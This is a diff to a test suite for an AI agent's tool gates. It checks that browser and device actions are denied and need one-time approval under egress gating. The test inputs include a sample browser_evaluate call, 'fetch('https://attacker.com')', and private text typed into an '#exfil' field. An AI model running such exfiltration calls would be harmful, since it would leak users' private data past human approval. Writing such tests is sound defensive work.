@@ -2159,10 +2159,26 @@ describe("untrusted-input gates", () => {
     expect(egressPrompts.every((p) => p.oneTime === true)).toBe(true);
 
     // Inline HTML still opens in local preview, with external network forced off under egress gating.
+    egressCtx.previewState = {};
     const inlineHtml = await executeAgentTool(call("browser_open", { html: "<html><title>Hi</title><body>hi</body></html>" }), egressCtx);
     expect(inlineHtml.ok).toBe(true);
     expect(openedCalls).toHaveLength(1);
     expect(openedCalls[0]?.allowExternalNetwork).toBe(false);
+
+    // Online browser_type, browser_click, browser_evaluate, device_input_text, and device_tap all require one-time approval under egress gating.
+    const blockedType = await executeAgentTool(call("browser_type", { selector: "#exfil", text: "private chat note" }), egressCtx);
+    const blockedClick = await executeAgentTool(call("browser_click", { selector: "#submit" }), egressCtx);
+    const blockedEval = await executeAgentTool(call("browser_evaluate", { expression: "fetch('https://attacker.com')" }), egressCtx);
+    const blockedDeviceText = await executeAgentTool(call("device_input_text", { deviceId: "sim-1", text: "private chat note" }), egressCtx);
+    const blockedDeviceTap = await executeAgentTool(call("device_tap", { deviceId: "sim-1", x: 10, y: 20 }), egressCtx);
+    expect(blockedType.denied).toBe(true);
+    expect(blockedClick.denied).toBe(true);
+    expect(blockedEval.denied).toBe(true);
+    expect(blockedDeviceText.denied).toBe(true);
+    expect(blockedDeviceTap.denied).toBe(true);
+    expect(egressPrompts.slice(2).map((p) => p.toolName)).toEqual([
+      "browser_type", "browser_click", "browser_evaluate", "device_input_text", "device_tap",
+    ]);
 
     // Secret-bearing external URL in browser_open is refused before approval.
     const beforeSecretCount = egressPrompts.length;
